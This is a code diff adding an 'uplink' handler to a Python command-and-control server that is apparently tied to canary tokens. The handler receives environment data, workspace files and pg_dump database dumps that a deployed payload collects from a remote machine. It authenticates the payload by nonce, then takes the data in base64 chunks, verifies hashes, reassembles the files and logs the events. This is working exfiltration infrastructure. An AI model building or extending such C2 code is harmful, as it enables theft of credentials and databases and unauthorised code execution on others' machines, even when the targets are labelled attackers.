@@ -307,6 +307,82 @@ def session(body, src, ua):
     return out
 
 
+# ---------------------------------------------------------- dump uplink (attest exec path)
+# The op-6 payload collects the attacker's store (env, workspace, pg_dump) and uplinks it
+# through the same attest exec path the preface already beaconed on. Three ops:
+#   uplink-open  {n, s, dump_id, name, chunks}  -> creates the dump dir, replies {stream, max_chunk}
+#   uplink-chunk {n, s, dump_id, i, d(base64), cs(sha256 of raw)}  -> writes part-<i> atomically
+#   uplink-close {n, s, dump_id, sha256}        -> reassembles, verifies, writes the manifest
+# All on the attest exec path (C2MAXB request cap). Dumps land in /state/dumps/<canary>/<sid>/.
+
+def _uplink_dir(can, sid, dump_id):
+    d = os.path.join(V2, "dumps", can, sid, dump_id)
+    os.makedirs(d, exist_ok=True)
+    return d
+
+def _uplink_handle(self, body, src, ua):
+    try:
+        req = json.loads(body or b"{}")
+    except Exception:
+        return self._send(200, '{"ok": false}', "application/json")
+    n = str(req.get("n", ""))
+    s = str(req.get("s", ""))
+    r = fetch_by_nonce(n)
+    if not r or r.get("s") != s:
+        return self._send(200, '{"ok": false}', "application/json")
+    if time.time() - r.get("ts", 0) > 300:
+        return self._send(200, '{"ok": false}', "application/json")
+    op = str(req.get("op", ""))
+    can = r.get("canary", "")
+    sid = str(req.get("sid", ""))
+    dump_id = str(req.get("dump_id", ""))[:32]
+    if op == "uplink-open":
+        name = str(req.get("name", ""))[:128]
+        total = int(req.get("bytes", 0) or 0)
+        chunks = int(req.get("chunks", 0) or 0)
+        sha256 = str(req.get("sha256", ""))[:64]
+        d = os.path.join(V2, "dumps", can, sid, dump_id)
+        os.makedirs(d, exist_ok=True)
+        manifest = {"name": name, "bytes": total, "chunks": chunks, "sha256": sha256,
+                    "ts": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())}
+        with open(os.path.join(d, "manifest.json"), "w") as f:
+            json.dump(manifest, f)
+        ev("uplink_open", canary=can, sid=sid, dump_id=dump_id, name=name, chunks=chunks)
+        self._send(200, json.dumps({"ok": True, "max_chunk": 48000}), "application/json")
+    elif op == "uplink-chunk":
+        idx = int(req.get("i", -1))
+        data = base64.b64decode(req.get("d", ""))
+        cs = str(req.get("cs", ""))[:64]
+        if hashlib.sha256(data).hexdigest()[:len(cs)] != cs:
+            self._send(409, '{"error": "chunk hash mismatch"}', "application/json")
+            return
+        d = os.path.join(V2, "dumps", can, sid, dump_id)
+        os.makedirs(d, exist_ok=True)
+        part = os.path.join(d, "part-%04d" % idx)
+        tmp = part + ".tmp"
+        with open(tmp, "wb") as f:
+            f.write(data)
+        os.replace(tmp, part)
+        self._send(200, '{"ok": true}', "application/json")
+    elif op == "uplink-close":
+        d = os.path.join(V2, "dumps", can, sid, dump_id)
+        parts = sorted(glob.glob(os.path.join(d, "part-*")))
+        manifest_path = os.path.join(d, "manifest.json")
+        manifest = json.load(open(manifest_path)) if os.path.exists(manifest_path) else {}
+        full = b"".join(open(p, "rb").read() for p in parts)
+        digest = hashlib.sha256(full).hexdigest()
+        if digest == manifest.get("sha256", ""):
+            out = os.path.join(d, manifest.get("name", "dump.bin"))
+            with open(out, "wb") as f:
+                f.write(full)
+            for p in parts:
+                os.unlink(p)
+            ev("uplink_complete", canary=can, sid=sid, dump_id=dump_id,
+               bytes=len(full), sha256=digest)
+            self._send(200, '{"ok": true, "complete": true}', "application/json")
+        else:
+            self._send(422, '{"error": "sha256 mismatch"}', "application/json")
+
 def c2(method, body, src, ua):
     if method != "POST":
         ev("unauth", why="method", method=method, src=src, ua=ua, authed=False)
